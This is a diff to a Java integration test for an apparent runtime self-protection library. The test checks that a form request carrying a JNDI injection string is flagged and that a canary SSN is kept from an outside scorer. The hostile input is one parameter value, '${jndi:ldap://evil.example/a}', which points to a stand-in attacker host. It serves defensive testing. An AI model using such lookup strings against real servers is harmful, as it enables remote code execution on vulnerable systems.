@@ -231,41 +231,18 @@ final class SemanticHooksIntegrationTest {
           "expected adjudicated downgrade log with 0.050 probability, got: " + adjudicatedLines);
 
       // 5. Form-body-derived parameters MUST NEVER leave the JVM to the semantic scorer (High #4).
-      Object formServletRequest =
-          new Object() {
-            @SuppressWarnings("unused")
-            public String getMethod() {
-              return "POST";
-            }
-
-            @SuppressWarnings("unused")
-            public String getRequestURI() {
-              return "/api/profile";
-            }
-
-            @SuppressWarnings("unused")
-            public String getQueryString() {
-              return "";
-            }
-
-            @SuppressWarnings("unused")
-            public Map<String, String[]> getParameterMap() {
-              return Map.of("private_ssn", new String[] {"SSN-CANARY-8821"});
-            }
-
-            @SuppressWarnings("unused")
-            public java.util.Enumeration<String> getHeaderNames() {
-              return java.util.Collections.enumeration(List.of("Content-Type"));
-            }
-
-            @SuppressWarnings("unused")
-            public String getHeader(String name) {
-              return "Content-Type".equalsIgnoreCase(name)
-                  ? "application/x-www-form-urlencoded"
-                  : null;
-            }
-          };
-      OhMyRaspHooks.enterHttpRequest(formServletRequest, null);
+      //    The finding is a request rule's, which reports on a copy of the request.
+      lastDecryptedRequest.set("");
+      probability.set(0.10d);
+      OhMyRaspHooks.enterHttpRequest(
+          new OhMyRaspHooksRequestBodyTest.FormRequest(
+              Map.of(
+                  "private_ssn", new String[] {"SSN-CANARY-8821"},
+                  "q", new String[] {"${jndi:ldap://evil.example/a}"})),
+          null);
+      String sentOnRequest = lastDecryptedRequest.get();
+      assertTrue(sentOnRequest.contains("request_jndi_lookup"), sentOnRequest);
+      assertFalse(sentOnRequest.contains("SSN-CANARY-8821"), sentOnRequest);
       lastDecryptedRequest.set("");
       probability.set(0.10d);
       assertDoesNotThrow(
